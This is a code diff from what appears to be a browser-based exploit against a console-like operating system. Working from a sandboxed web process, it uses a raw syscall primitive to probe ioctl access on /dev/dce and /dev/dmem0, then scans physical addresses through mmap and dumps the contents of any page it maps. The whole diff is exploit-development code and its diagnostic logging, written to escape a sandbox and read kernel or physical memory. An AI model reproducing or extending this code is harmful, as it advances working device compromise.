@@ -1563,12 +1563,59 @@ async function attempt(ctx, opts) {
         if (_qe !== 22) break; // stop if not EINVAL (ENOTTY etc means bad cmd)
       }
 
-      // 2a. FIONBIO reachability probe — any fd supports this
-      //     rv=0  -> ioctl path is live; EINVAL on ALLOCATE is a data issue
-      //     rv=-1 -> sandbox blocks all ioctls on this fd
+      // 2a. Pipe FIONBIO — baseline: does ioctl work at all from WebProcess?
+      //     rv=0 => ioctl syscall is live; dmem0 is specifically blocked
+      //     rv=-1 e=22 => ioctl syscall itself is globally blocked/dead
+      { const _pp = alloc(16); wipe(_pp, 16);
+        const _pprv = sc(S.pipe, _pp.at).i32;  // syscall 42
+        if (_pprv === 0) {
+          const _pfr = _pp.dv.getInt32(0,true);
+          const _fb2 = alloc(4); wipe(_fb2, 4);
+          const _p2rv = sc(S.ioctl, _pfr, 0x8004667e, _fb2.at).i32;
+          say("[dmem] pipe_FIONBIO rv=" + _p2rv + " e=" + host().errno());
+          sc(S.close, _pfr); sc(S.close, _pp.dv.getInt32(4,true));
+        } else { say("[dmem] pipe() failed e=" + host().errno()); }
+      }
+      // 2b. dce FIONBIO — if dce ioctls are reachable when dmem0 is not
+      { const _dcFd = sc(S.open, cstr("/dev/dce").at, 0).i32;
+        if (_dcFd >= 0) {
+          const _fb3 = alloc(4); wipe(_fb3, 4);
+          const _dcrv = sc(S.ioctl, _dcFd, 0x8004667e, _fb3.at).i32;
+          say("[dmem] dce_FIONBIO rv=" + _dcrv + " e=" + host().errno());
+          // also try DIRECT_MEMORY_QUERY on dce just to probe
+          const _fb4 = alloc(0x20); wipe(_fb4, 0x20);
+          const _dqrv = sc(S.ioctl, _dcFd, 0xc010a406, _fb4.at).i32;
+          say("[dmem] dce_QUERY rv=" + _dqrv + " e=" + host().errno());
+          sc(S.close, _dcFd);
+        } else { say("[dmem] dce open failed e=" + host().errno()); }
+      }
+      // 2c. dmem0 mmap physAddr scan — mmap returned EPERM(1) not EINVAL(22),
+      //     suggesting it's NOT sandbox-blocked; try physical offsets > 0
+      //     EPERM = driver rejects that PA (not allocated to us)
+      //     valid VA = mapped physical page
+      { const _scans = [0, 0x1000, 0x200000, 0x1000000, 0x8000000, 0x40000000];
+        for (let _si = 0; _si < _scans.length; _si++) {
+          const _soff = _scans[_si];
+          const _smm = sc(S.mmap, 0, 0x1000, 1, 1, _dmFd, _soff);
+          const _slo = _smm.lo >>> 0, _shi = _smm.hi >>> 0;
+          const _se = host().errno();
+          say("[dmem] mmap_scan pa=0x"+_soff.toString(16)+" lo=0x"+_slo.toString(16)+" e="+_se);
+          if (!(_slo === 0xffffffff && _shi === 0xffffffff)) {
+            say("[dmem] *** mmap_scan HIT pa=0x"+_soff.toString(16)+" va=0x"+_shi.toString(16)+_slo.toString(16).padStart(8,"0"));
+            // read first 32 bytes and log
+            let _rxs = "";
+            for (let _ri = 0; _ri < 32; _ri += 4) {
+              _rxs += _smm.dv ? "?" : sc.read32(v(_slo,_shi), _ri).toString(16).padStart(8,"0") + " ";
+            }
+            say("[dmem] data: " + _rxs);
+            break; // stop at first success
+          }
+        }
+      }
+      // placeholder for original FIONBIO dmem0 test (now known rv=-1 e=22)
       { const _fb = alloc(4); wipe(_fb, 4);
         const _fbrv = sc(S.ioctl, _dmFd, 0x8004667e, _fb.at).i32;
-        say("[dmem] FIONBIO rv=" + _fbrv + " e=" + host().errno()); }
+        say("[dmem] dmem_FIONBIO rv=" + _fbrv + " e=" + host().errno()); }
 
       // 2b. DIRECT_MEMORY_ALLOCATE 0xc028a401 Option A: physAddr output at [0]
       //     [0 ]: physAddr placeholder (output written by kernel on success)
